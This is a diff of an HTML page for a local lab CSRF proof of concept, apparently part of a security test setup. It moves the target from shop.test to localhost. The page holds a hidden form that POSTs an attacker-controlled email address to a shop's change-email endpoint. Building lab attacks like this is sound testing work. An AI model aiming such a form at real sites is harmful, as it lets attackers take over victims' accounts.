@@ -10,9 +10,9 @@
 </head>
 <body>
   <div class="box">
-    <h1>Local Attacker Test Site (<code>attacker.test</code>)</h1>
-    <p>Controlled lab CSRF PoC targeting <code>http://shop.test:3000/change-email</code> (or <code>http://127.0.0.1:3000/change-email</code>).</p>
-    <form id="csrf-form" action="http://shop.test:3000/change-email" method="POST">
+    <h1>Local Attacker Test Site (<code>127.0.0.1:4000</code>)</h1>
+    <p>Controlled lab CSRF PoC targeting <code>http://localhost:3000/change-email</code> (cross-site from <code>127.0.0.1</code>).</p>
+    <form id="csrf-form" action="http://localhost:3000/change-email" method="POST">
       <input type="hidden" name="email" value="pwned-by-csrf@attacker.test" />
       <button type="submit">Trigger CSRF Email Change</button>
     </form>
